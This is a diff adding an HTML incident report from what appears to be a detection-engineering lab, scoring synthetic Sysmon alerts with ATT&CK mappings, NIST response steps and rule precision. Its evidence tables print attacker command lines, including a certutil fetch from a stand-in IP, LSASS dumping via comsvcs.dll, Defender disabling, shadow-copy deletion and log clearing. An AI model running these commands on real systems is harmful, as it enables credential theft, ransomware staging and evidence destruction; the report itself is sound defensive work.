@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Detection &amp; Incident Response Report</title>
+<style>
+:root{--bg:#0f1720;--panel:#16212d;--line:#253445;--text:#e6edf3;--muted:#8b9bb0;--p1:#d62828;--p2:#f77f00;--p3:#fcbf49;--p4:#8d99ae;--ok:#2a9d8f}
+*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--text);font-family:"Segoe UI",system-ui,sans-serif}
+main{max-width:1240px;margin:0 auto;padding:28px 24px 64px}h1{margin:0 0 4px;font-size:25px}h2{font-size:18px;margin:0 0 8px}
+h3{font-size:13px;color:var(--muted);text-transform:uppercase;letter-spacing:.05em;margin:18px 0 8px}.muted{color:var(--muted);font-size:13px}
+.tiles{display:grid;grid-template-columns:repeat(4,1fr);gap:12px;margin:18px 0}.tile{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:12px 14px}
+.tile .v{font-size:26px;font-weight:600}.tile .k{font-size:12px;color:var(--muted);text-transform:uppercase}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:18px 20px;margin:18px 0}
+table{width:100%;border-collapse:collapse;font-size:12.5px}th,td{text-align:left;padding:7px 8px;border-bottom:1px solid var(--line);vertical-align:top}
+th{color:var(--muted);font-size:11.5px;text-transform:uppercase}code{background:#0b1118;padding:1px 5px;border-radius:4px;word-break:break-all;font-size:12px}
+.sev{display:inline-block;padding:3px 10px;border-radius:10px;font-weight:700;font-size:12px;color:#111}.P1{background:var(--p1);color:#fff}.P2{background:var(--p2)}.P3{background:var(--p3)}.P4{background:var(--p4)}
+.chain{display:flex;flex-wrap:wrap;gap:6px;margin:6px 0}.chain span{background:#0b1118;border:1px solid var(--line);border-radius:14px;padding:3px 10px;font-size:12px}
+.chain span:not(:last-child)::after{content:" →";color:var(--muted)}
+.pass{color:var(--ok);font-weight:700}.fail{color:var(--p1);font-weight:700}
+ul{margin:4px 0 0 18px;padding:0}
+</style></head><body><main>
+<h1>Detection &amp; Incident Response Report</h1>
+<div class="muted">sigma-detection-ir-lab v0.1.0 · 2026-12-07 19:48 UTC · synthetic Sysmon events</div>
+<div class="tiles">
+  <div class="tile"><div class="k">Alerts</div><div class="v">13</div></div>
+  <div class="tile"><div class="k">Incidents</div><div class="v">2</div></div>
+  <div class="tile"><div class="k">Highest severity</div><div class="v">P1</div></div>
+  <div class="tile"><div class="k">Detection validation</div><div class="v pass">PASS</div></div>
+</div>
+
+<div class="card"><h2>Incident queue</h2><table><thead><tr><th>Severity</th><th>Score</th><th>Incident</th><th>Host</th><th>Asset</th><th>Alerts</th><th>Tactics</th></tr></thead><tbody>
+<tr><td><span class="sev P1">P1</span></td><td>100</td><td>INC-20261203-001</td><td>WS-FIN-07.corp.local</td><td>high · Finance workstation (payments)</td><td>12</td><td>initial-access, execution, persistence, defense-evasion, credential-access, discovery, command-and-control, impact</td></tr><tr><td><span class="sev P3">P3</span></td><td>41</td><td>INC-20261203-002</td><td>SRV-UPD-01.corp.local</td><td>medium · SCCM / update server</td><td>1</td><td>execution, defense-evasion</td></tr>
+</tbody></table></div>
+
+
+<div class="card">
+  <div style="display:flex;justify-content:space-between;flex-wrap:wrap;gap:12px"><div><h2>INC-20261203-001 · WS-FIN-07.corp.local</h2>
+  <div class="muted">2026-12-03T09:14:06.000Z → 2026-12-03T09:42:12.000Z · users CORP\a.weber</div></div>
+  <div><span class="sev P1">P1</span> <span class="muted">score 100/100</span></div></div>
+  <h3>Kill chain</h3><div class="chain"><span>initial-access</span><span>execution</span><span>persistence</span><span>defense-evasion</span><span>credential-access</span><span>discovery</span><span>command-and-control</span><span>impact</span></div>
+  <h3>Timeline</h3>
+  <table><thead><tr><th>Time</th><th>Prio</th><th>Rule</th><th>ATT&amp;CK</th><th>Evidence</th></tr></thead><tbody>
+  <tr><td>09:14:06</td><td>68</td><td>Office Application Spawns Shell or Script Host<div class="muted">high</div></td><td>T1566.001, T1204.002</td><td><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -nop -w hidden -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQA</code></td></tr><tr><td>09:14:06</td><td>45</td><td>PowerShell Encoded Command<div class="muted">medium</div></td><td>T1059.001, T1027</td><td><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -nop -w hidden -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQA</code></td></tr><tr><td>09:14:42</td><td>68</td><td>Certutil Used to Download a File<div class="muted">high</div></td><td>T1105</td><td><code>C:\Windows\System32\certutil.exe -urlcache -split -f http://198.51.100.200/p.dat C:\Users\Public\p.dll</code></td></tr><tr><td>09:16:00</td><td>22</td><td>Account and Privileged Group Discovery<div class="muted">low</div></td><td>T1033, T1087.002</td><td><code>whoami /all</code></td></tr><tr><td>09:16:30</td><td>22</td><td>Account and Privileged Group Discovery<div class="muted">low</div></td><td>T1033, T1087.002</td><td><code>net group &#34;domain admins&#34; /domain</code></td></tr><tr><td>09:18:00</td><td>45</td><td>Scheduled Task Created From Command Line<div class="muted">medium</div></td><td>T1053.005</td><td><code>schtasks /create /tn &#34;OneDrive Sync Helper&#34; /tr &#34;rundll32 C:\Users\Public\p.dll,Start&#34; /sc onlogon /rl highest</code></td></tr><tr><td>09:22:00</td><td>90</td><td>LSASS Dump via comsvcs.dll MiniDump<div class="muted">critical</div></td><td>T1003.001, T1218.011</td><td><code>C:\Windows\System32\rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Users\Public\lsass.dmp full</code></td></tr><tr><td>09:22:00</td><td>68</td><td>Suspicious Access to LSASS Memory<div class="muted">high</div></td><td>T1003.001</td><td><code>C:\Windows\System32\rundll32.exe → C:\Windows\System32\lsass.exe</code></td></tr><tr><td>09:30:00</td><td>68</td><td>Microsoft Defender Protection Disabled via PowerShell<div class="muted">high</div></td><td>T1562.001</td><td><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true -ExclusionPath C:\Users\Public</code></td></tr><tr><td>09:41:00</td><td>90</td><td>Volume Shadow Copies Deleted<div class="muted">critical</div></td><td>T1490</td><td><code>vssadmin.exe delete shadows /all /quiet</code></td></tr><tr><td>09:42:00</td><td>68</td><td>Windows Event Log Cleared With wevtutil<div class="muted">high</div></td><td>T1070.001</td><td><code>wevtutil.exe cl Security</code></td></tr><tr><td>09:42:12</td><td>68</td><td>Windows Event Log Cleared With wevtutil<div class="muted">high</div></td><td>T1070.001</td><td><code>wevtutil.exe cl System</code></td></tr>
+  </tbody></table>
+  <h3>Indicators from command lines</h3><ul><li>url: <code>http://198.51.100.200/p.dat</code> </li><li>file: <code>C:\Users\Public\lsass.dmp</code> <code>C:\Users\Public\p.dll</code> </li><li>task: <code>OneDrive Sync Helper</code> </li><li>decoded_powershell: <code>$c=New-Object Net.WebClient</code> </li></ul>
+  <h3>Response (NIST SP 800-61)</h3>
+  <ul><li><b>Contain:</b> isolate WS-FIN-07.corp.local; disable and reset CORP\a.weber</li>
+  <li><b>T1003.001</b> OS Credential Dumping: LSASS Memory: Assume all credentials used on the host are compromised. <span class="muted">Eradicate/recover:</span> Reset passwords of every account that logged on to the host; reset KRBTGT twice if a domain admin was exposed; enable LSA protection / Credential Guard.</li><li><b>T1053.005</b> Scheduled Task/Job: Scheduled Task: Record the task name and action as an IOC. <span class="muted">Eradicate/recover:</span> Delete the scheduled task (schtasks /delete /tn &lt;name&gt; /f) and its payload.</li><li><b>T1059.001</b> Command and Scripting Interpreter: PowerShell: Decode the encoded command (base64, UTF-16LE) and extract IOCs. <span class="muted">Eradicate/recover:</span> Enable PowerShell Script Block Logging and Constrained Language Mode where possible.</li><li><b>T1070.001</b> Indicator Removal: Clear Windows Event Logs: Pull forwarded logs from the SIEM; local logs were cleared. <span class="muted">Eradicate/recover:</span> Make sure logs are forwarded in near real time; alert on 1102/104.</li><li><b>T1087.002</b> Account Discovery: Domain Account: Note which groups/users were enumerated. <span class="muted">Eradicate/recover:</span> Review privileged group membership for unexpected changes.</li><li><b>T1105</b> Ingress Tool Transfer: Block the download URL/IP at proxy and firewall; collect the downloaded file for analysis. <span class="muted">Eradicate/recover:</span> Delete the dropped payload; hunt for the same hash fleet-wide.</li><li><b>T1490</b> Inhibit System Recovery: Treat as imminent ransomware: isolate immediately. <span class="muted">Eradicate/recover:</span> Restore from offline/immutable backups; shadow copies are gone.</li><li><b>T1562.001</b> Impair Defenses: Disable or Modify Tools: Check Defender status and exclusions on the host. <span class="muted">Eradicate/recover:</span> Re-enable real-time protection, remove malicious exclusions, enable Tamper Protection.</li><li><b>T1566.001</b> Phishing: Spearphishing Attachment: Quarantine the delivering email in all mailboxes; block sender and attachment hash. <span class="muted">Eradicate/recover:</span> Remove the document from the endpoint and mail store.</li></ul>
+</div>
+
+<div class="card">
+  <div style="display:flex;justify-content:space-between;flex-wrap:wrap;gap:12px"><div><h2>INC-20261203-002 · SRV-UPD-01.corp.local</h2>
+  <div class="muted">2026-12-03T09:25:00.000Z → 2026-12-03T09:25:00.000Z · users NT AUTHORITY\SYSTEM</div></div>
+  <div><span class="sev P3">P3</span> <span class="muted">score 41/100</span></div></div>
+  <h3>Kill chain</h3><div class="chain"><span>execution</span><span>defense-evasion</span></div>
+  <h3>Timeline</h3>
+  <table><thead><tr><th>Time</th><th>Prio</th><th>Rule</th><th>ATT&amp;CK</th><th>Evidence</th></tr></thead><tbody>
+  <tr><td>09:25:00</td><td>36</td><td>PowerShell Encoded Command<div class="muted">medium</div></td><td>T1059.001, T1027</td><td><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoLogo -NonInteractive -enc RwBlAHQALQBIAG8AdABGAGkAeAA=</code></td></tr>
+  </tbody></table>
+  <h3>Indicators from command lines</h3><ul><li>decoded_powershell: <code>Get-HotFix</code> </li></ul>
+  <h3>Response (NIST SP 800-61)</h3>
+  <ul>
+  <li><b>T1059.001</b> Command and Scripting Interpreter: PowerShell: Decode the encoded command (base64, UTF-16LE) and extract IOCs. <span class="muted">Eradicate/recover:</span> Enable PowerShell Script Block Logging and Constrained Language Mode where possible.</li></ul>
+</div>
+
+
+<div class="card"><h2>Detection validation</h2>
+<p class="muted">24 labelled events · TP 13 · FP 0 · FN 0</p>
+<table><thead><tr><th>Rule</th><th>TP</th><th>FP</th><th>FN</th><th>Precision</th><th>Recall</th></tr></thead><tbody>
+<tr><td>Suspicious Access to LSASS Memory</td><td>1</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>Account and Privileged Group Discovery</td><td>2</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>Certutil Used to Download a File</td><td>1</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>LSASS Dump via comsvcs.dll MiniDump</td><td>1</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>Microsoft Defender Protection Disabled via PowerShell</td><td>1</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>Windows Event Log Cleared With wevtutil</td><td>2</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>Office Application Spawns Shell or Script Host</td><td>1</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>PowerShell Encoded Command</td><td>2</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>Scheduled Task Created From Command Line</td><td>1</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr><tr><td>Volume Shadow Copies Deleted</td><td>1</td><td>0</td><td>0</td><td>1.0</td><td>1.0</td></tr>
+</tbody></table></div>
+<p class="muted">All events are synthetic and written by hand from documented attacker tradecraft; precision/recall describe this dataset only.</p>
+</main></body></html>
